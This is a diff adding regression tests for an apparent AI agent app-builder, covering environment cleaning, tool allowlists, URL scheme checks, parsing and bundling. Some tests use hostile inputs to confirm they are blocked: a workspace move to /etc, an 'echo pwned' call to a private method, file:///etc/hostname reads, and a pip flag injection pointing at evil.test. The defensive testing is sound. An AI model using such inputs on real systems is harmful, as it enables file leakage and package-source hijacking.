@@ -497,5 +497,118 @@ class TestNativeGuiPreview(unittest.TestCase):
                 self.assertEqual(picked, "/usr/bin/python3")
 
 
+class TestRegressionsV105(unittest.TestCase):
+    def test_clean_subprocess_env_restores_pyinstaller_ld_library_path(self):
+        import sys
+        from core.env_utils import clean_subprocess_env
+
+        fake_env = {
+            "PATH": "/usr/bin:/bin",
+            "LD_LIBRARY_PATH": "/opt/linux-ai-builder/_internal:/usr/lib",
+            "LD_LIBRARY_PATH_ORIG": "/custom/lib",
+            "QT_PLUGIN_PATH": "/opt/linux-ai-builder/_internal/PyQt6/Qt6/plugins",
+        }
+        with patch.object(sys, "frozen", True, create=True), patch.object(
+            sys, "_MEIPASS", "/opt/linux-ai-builder/_internal", create=True
+        ):
+            cleaned = clean_subprocess_env(base_env=fake_env)
+            self.assertEqual(cleaned["LD_LIBRARY_PATH"], "/custom/lib")
+            self.assertNotIn("QT_PLUGIN_PATH", cleaned)
+
+        fake_env_no_orig = {
+            "PATH": "/usr/bin:/bin",
+            "LD_LIBRARY_PATH": "/opt/linux-ai-builder/_internal",
+        }
+        with patch.object(sys, "frozen", True, create=True), patch.object(
+            sys, "_MEIPASS", "/opt/linux-ai-builder/_internal", create=True
+        ):
+            cleaned2 = clean_subprocess_env(base_env=fake_env_no_orig)
+            self.assertNotIn("LD_LIBRARY_PATH", cleaned2)
+
+    def test_agent_tool_allowlist_blocks_internal_methods(self):
+        with tempfile.TemporaryDirectory() as ws:
+            worker = AutonomousAgentWorker(prompt="test", workspace_dir=ws, enable_ui_bridges=False)
+            res_set = worker._execute_tool("set_workspace", {"path": "/etc"})
+            self.assertIn("not permitted", res_set)
+            self.assertEqual(worker.registry.workspace_dir, os.path.realpath(ws))
+
+            res_priv = worker._execute_tool("_run_argv", {"argv": ["echo", "pwned"]})
+            self.assertIn("not permitted", res_priv)
+
+    def test_url_tools_block_file_scheme_and_list_files_allows_build_dir_name(self):
+        with tempfile.TemporaryDirectory(prefix="pc-builder-") as ws:
+            reg = ToolRegistry(workspace_dir=ws)
+            reg.create_file("index.html", "<h1>Hi</h1>")
+            self.assertIn("index.html", reg.list_files())
+
+            res_doc = reg.fetch_web_doc("file:///etc/hostname")
+            self.assertIn("Sadece http:// ve https://", res_doc)
+
+            res_dl = reg.download_file_from_url("file:///etc/hostname", "leak.txt")
+            self.assertIn("Sadece http:// ve https://", res_dl)
+            self.assertFalse(os.path.exists(os.path.join(ws, "leak.txt")))
+
+            # Flag injection blocked in install_package, while version specifiers pass validation
+            res_flag = reg.install_package("--index-url=http://evil.test/pkg", manager="pip")
+            self.assertIn("Güvenlik Kalkanı", res_flag)
+
+    def test_code_parser_safe_replace_chat_strip_and_extensionless_files(self):
+        orig = "const a = 1;\nconst b = 2;\nconst c = 3;\nconst d = 4;\n"
+        # Non-matching fallback MUST NOT delete unrelated lines
+        res = HybridCodeParser.smart_replace_code(orig, "const\nnonexistent_2\nnonexistent_3", "REPLACED")
+        self.assertEqual(res, orig)
+
+        # Normal prose containing '<' must not be truncated
+        self.assertEqual(
+            HybridCodeParser.strip_tools_and_code_for_chat("Ensure value is < 10."),
+            "Ensure value is < 10.",
+        )
+
+        for fname in ("Makefile", "Dockerfile", ".gitignore", "style.css", "src/game.js"):
+            self.assertTrue(HybridCodeParser.is_valid_completed_filename(fname), fname)
+
+    def test_esm_threejs_diagnostics_and_rust_anon_lifetime(self):
+        with tempfile.TemporaryDirectory() as ws:
+            js_path = os.path.join(ws, "game.js")
+            with open(js_path, "w", encoding="utf-8") as f:
+                f.write("import * as THREE from 'three';\nexport function init() { return new THREE.Scene(); }\n")
+            issues = ProjectDiagnosticsEngine.audit_file(js_path)
+            self.assertEqual(issues, [])
+
+        rs_code = "impl fmt::Display for Foo { fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result { Ok(()) } }\n"
+        self.assertEqual(ProjectDiagnosticsEngine._check_balanced_brackets(rs_code, "lib.rs", "rs"), [])
+
+    def test_bundler_tsconfig_https_url_r3f_pin_and_error_boundary_order(self):
+        with tempfile.TemporaryDirectory() as ws:
+            with open(os.path.join(ws, "tsconfig.json"), "w", encoding="utf-8") as f:
+                f.write('{\n  // comment\n  "$schema": "https://json.schemastore.org/tsconfig",\n  "compilerOptions": { "paths": { "@app/*": ["./src/*"] } }\n}\n')
+            aliases = PreviewBundler._detect_path_aliases(ws)
+            self.assertEqual(aliases.get("@app/"), "src/")
+
+            os.makedirs(os.path.join(ws, "src"), exist_ok=True)
+            with open(os.path.join(ws, "src", "App.tsx"), "w", encoding="utf-8") as f:
+                f.write("import React from 'react';\nimport { Canvas } from '@react-three/fiber';\nexport default function App() { return <Canvas />; }\n")
+            bundled = PreviewBundler.bundle_workspace(ws)
+            self.assertIn("@react-three/fiber@8.15.12", bundled)
+            self.assertLess(
+                bundled.index("if (path === 'react-dom/client' || path === 'react-dom')"),
+                bundled.index("if (window.__externals[path]) return window.__externals[path];"),
+            )
+
+    def test_llm_client_merges_consecutive_tool_results_in_hybrid_mode(self):
+        from core.llm_client import LLMClient
+        msgs = [
+            {"role": "user", "content": "Build app"},
+            {"role": "assistant", "content": "", "tool_calls": [{"id": "1"}, {"id": "2"}]},
+            {"role": "tool", "name": "create_file", "content": "OK 1"},
+            {"role": "tool", "name": "create_file", "content": "OK 2"},
+        ]
+        hybrid = LLMClient._convert_to_hybrid_messages(msgs)
+        roles = [m["role"] for m in hybrid]
+        self.assertEqual(roles, ["user", "assistant", "user"])
+        self.assertIn("OK 1", hybrid[-1]["content"])
+        self.assertIn("OK 2", hybrid[-1]["content"])
+
+
 if __name__ == "__main__":
     unittest.main()
